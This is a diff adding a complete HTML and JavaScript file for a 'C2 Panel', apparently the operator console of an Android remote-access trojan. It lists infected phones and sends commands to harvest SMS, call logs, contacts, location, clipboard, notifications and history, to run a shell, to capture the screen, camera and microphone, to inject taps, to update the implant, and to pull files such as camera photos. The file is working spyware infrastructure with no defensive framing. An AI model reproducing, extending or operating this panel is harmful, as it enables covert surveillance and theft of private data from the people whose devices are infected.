@@ -1,0 +1,385 @@
+<!doctype html>
+<html>
+
+<head>
+    <meta charset="utf-8">
+    <title>C2 Panel</title>
+    <style>
+        :root {
+            --bg: #0f1115;
+            --card: #171a21;
+            --line: #242938;
+            --fg: #e6e9ef;
+            --dim: #8a93a6;
+            --acc: #4f8cff;
+            --ok: #3ec98b;
+            --err: #ff5d5d;
+        }
+
+        * {
+            box-sizing: border-box;
+        }
+
+        body {
+            margin: 0;
+            font: 14px/1.4 ui-monospace, Menlo, monospace;
+            background: var(--bg);
+            color: var(--fg);
+        }
+
+        header {
+            padding: 14px 20px;
+            border-bottom: 1px solid var(--line);
+            display: flex;
+            gap: 12px;
+            align-items: center;
+        }
+
+        header h1 {
+            font-size: 15px;
+            margin: 0;
+            font-weight: 600;
+            letter-spacing: .5px;
+        }
+
+        .grow {
+            flex: 1;
+        }
+
+        input,
+        button,
+        select {
+            background: #0b0d12;
+            color: var(--fg);
+            border: 1px solid var(--line);
+            border-radius: 6px;
+            padding: 7px 10px;
+            font: inherit;
+        }
+
+        button {
+            cursor: pointer;
+        }
+
+        button:hover {
+            border-color: var(--acc);
+        }
+
+        button.primary {
+            background: var(--acc);
+            border-color: var(--acc);
+            color: #fff;
+        }
+
+        main {
+            display: grid;
+            grid-template-columns: 340px 1fr;
+            height: calc(100vh - 57px);
+        }
+
+        aside {
+            border-right: 1px solid var(--line);
+            overflow: auto;
+        }
+
+        .client {
+            padding: 10px 14px;
+            border-bottom: 1px solid var(--line);
+            cursor: pointer;
+        }
+
+        .client:hover {
+            background: #12151c;
+        }
+
+        .client.active {
+            background: #1a2030;
+        }
+
+        .client .id {
+            font-size: 12px;
+            color: var(--dim);
+            word-break: break-all;
+        }
+
+        .client .meta {
+            font-size: 11px;
+            color: var(--dim);
+            margin-top: 3px;
+        }
+
+        .dot {
+            display: inline-block;
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background: var(--dim);
+            margin-right: 6px;
+        }
+
+        .dot.on {
+            background: var(--ok);
+        }
+
+        .dot.off {
+            background: var(--err);
+        }
+
+        section {
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .toolbar {
+            padding: 10px 14px;
+            border-bottom: 1px solid var(--line);
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .toolbar select {
+            flex: 0 0 auto;
+        }
+
+        .toolbar input.arg {
+            flex: 1 1 200px;
+        }
+
+        .log {
+            flex: 1;
+            overflow: auto;
+            padding: 14px;
+            font-size: 13px;
+        }
+
+        .entry {
+            margin-bottom: 14px;
+            padding: 10px;
+            background: var(--card);
+            border: 1px solid var(--line);
+            border-radius: 8px;
+        }
+
+        .entry .hd {
+            font-size: 11px;
+            color: var(--dim);
+            margin-bottom: 6px;
+        }
+
+        .entry pre {
+            margin: 0;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+
+        .err {
+            color: var(--err);
+        }
+
+        .ok {
+            color: var(--ok);
+        }
+
+        .empty {
+            color: var(--dim);
+            text-align: center;
+            margin-top: 40px;
+        }
+    </style>
+</head>
+
+<body>
+
+    <header>
+        <h1>C2 PANEL</h1>
+        <div class="grow"></div>
+        <button id="refresh">refresh</button>
+    </header>
+
+    <main>
+        <aside id="clients">
+            <div class="empty">no clients yet</div>
+        </aside>
+        <section>
+            <div class="toolbar">
+                <select id="cmd">
+                    <option>device</option>
+                    <option>sms</option>
+                    <option>calls</option>
+                    <option>contacts</option>
+                    <option>apps</option>
+                    <option>location</option>
+                    <option>clipboard</option>
+                    <option>notifications</option>
+                    <option>urls</option>
+                    <option>logs</option>
+                    <option>history</option>
+                    <option>sms_live</option>
+                    <option>shell</option>
+                    <option>screenshot</option>
+                    <option>camera</option>
+                    <option>mic</option>
+                    <option>screencap</option>
+                    <option>tap</option>
+                    <option>swipe</option>
+                    <option>download</option>
+                    <option>update</option>
+                </select>
+                <input id="arg" class="arg" placeholder="arg">
+                <button id="send" class="primary">send</button>
+                <button id="upBtn">upload file</button>
+                <button id="dlBtn">download file</button>
+                <input type="file" id="filePick" style="display:none">
+            </div>
+            <div class="log" id="log">
+                <div class="empty">select a client and send a command</div>
+            </div>
+        </section>
+    </main>
+
+    <script>
+        const $ = s => document.querySelector(s);
+        let ACTIVE = null;
+
+        function api(path, opts = {}) {
+            opts.headers = Object.assign(
+                { "Content-Type": "application/json" },
+                opts.headers || {}
+            );
+            return fetch(path, opts).then(r => r.json());
+        }
+
+        async function loadClients() {
+            try {
+                const r = await api("/admin/clients");
+                renderClients(r.error ? {} : r);
+            } catch (e) { renderClients({}); }
+        }
+
+        function renderClients(map) {
+            const ids = Object.keys(map);
+            const box = $("#clients");
+            if (!ids.length) { box.innerHTML = '<div class="empty">no clients yet</div>'; return; }
+            box.innerHTML = "";
+            for (const id of ids) {
+                const c = map[id];
+                const el = document.createElement("div");
+                el.className = "client" + (id === ACTIVE ? " active" : "");
+                el.innerHTML = `<div class="id">${id}</div>
+      <div class="meta"><span class="dot ${c.ago < 15 ? "on" : "off"}"></span>
+      ${c.ago}s ago · ${c.pending} pending</div>`;
+                el.onclick = () => { ACTIVE = id; renderClients(map); };
+                box.appendChild(el);
+            }
+        }
+
+        function addEntry(title, body, cls = "") {
+            const log = $("#log");
+            if (log.querySelector(".empty")) log.innerHTML = "";
+            const div = document.createElement("div");
+            div.className = "entry";
+            div.innerHTML = `<div class="hd">${title}</div><pre class="${cls}">${("" + body).replace(/[&<>]/g, m => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' }[m]))
+                }</pre>`;
+            log.appendChild(div);
+            log.scrollTop = log.scrollHeight;
+        }
+
+        async function sendCmd() {
+            if (!ACTIVE) { addEntry("error", "no client selected", "err"); return; }
+            const cmd = $("#cmd").value;
+            const arg = $("#arg").value;
+            addEntry(`→ ${cmd}${arg ? " " + arg : ""}`, "sending...");
+            try {
+                const r = await api("/admin/send", {
+                    method: "POST",
+                    body: JSON.stringify({ client_id: ACTIVE, cmd, arg }),
+                });
+                if (r.error) { addEntry("error", r.error, "err"); return; }
+                waitResult(r.command_id, cmd);
+            } catch (e) { addEntry("error", e.toString(), "err"); }
+        }
+
+        async function waitResult(cmdId, label) {
+            for (let i = 0; i < 60; i++) {
+                await new Promise(r => setTimeout(r, 1000));
+                try {
+                    const r = await api("/admin/result/" + cmdId);
+                    if (r.done) {
+                        const out = r.err ? r.err
+                            : (typeof r.data === "string" ? r.data : JSON.stringify(r.data, null, 2));
+                        addEntry(`← ${label}`, out || "(empty)", r.err ? "err" : "ok");
+                        return;
+                    }
+                } catch (e) { }
+            }
+            addEntry(`← ${label}`, "timeout", "err");
+        }
+
+        $("#send").onclick = sendCmd;
+        $("#arg").onkeydown = e => { if (e.key === "Enter") sendCmd(); };
+        $("#refresh").onclick = loadClients;
+
+        $("#upBtn").onclick = () => {
+            if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
+            $("#filePick").click();
+        };
+
+        $("#filePick").onchange = async (e) => {
+            const f = e.target.files[0];
+            if (!f) return;
+            const remote = prompt("remote path on phone:", "/sdcard/Download/" + f.name);
+            if (!remote) { $("#filePick").value = ""; return; }
+            const fd = new FormData();
+            fd.append("client_id", ACTIVE);
+            fd.append("remote_path", remote);
+            fd.append("file", f);
+            addEntry(`→ upload ${f.name} (${f.size}B) -> ${remote}`, "sending...");
+            try {
+                const r = await fetch("/admin/upload", { method: "POST", body: fd });
+                const j = await r.json();
+                if (j.error) { addEntry("error", j.error, "err"); return; }
+                waitResult(j.command_id, "upload");
+            } catch (err) { addEntry("error", err.toString(), "err"); }
+            finally { $("#filePick").value = ""; }
+        };
+
+        $("#dlBtn").onclick = async () => {
+            if (!ACTIVE) { addEntry("error", "pick a client first", "err"); return; }
+            const path = prompt("remote path on phone:", "/sdcard/DCIM/Camera/");
+            if (!path) return;
+            addEntry(`→ download ${path}`, "sending...");
+            try {
+                const r = await api("/admin/send", {
+                    method: "POST",
+                    body: JSON.stringify({ client_id: ACTIVE, cmd: "download", arg: path }),
+                });
+                if (r.error) { addEntry("error", r.error, "err"); return; }
+                waitDownload(r.command_id);
+            } catch (e) { addEntry("error", e.toString(), "err"); }
+        };
+
+        async function waitDownload(cmdId) {
+            for (let i = 0; i < 120; i++) {
+                await new Promise(r => setTimeout(r, 1000));
+                const r = await api("/admin/result/" + cmdId);
+                if (r.done) {
+                    if (r.err) { addEntry("← download", r.err, "err"); return; }
+                    const a = document.createElement("a");
+                    a.href = "/admin/download/" + cmdId;
+                    a.download = "";
+                    a.click();
+                    addEntry("← download", "saved to browser downloads", "ok");
+                    return;
+                }
+            }
+            addEntry("← download", "timeout", "err");
+        }
+
+        loadClients();
+        setInterval(loadClients, 5000);
+    </script>
+</body>
+
+</html>
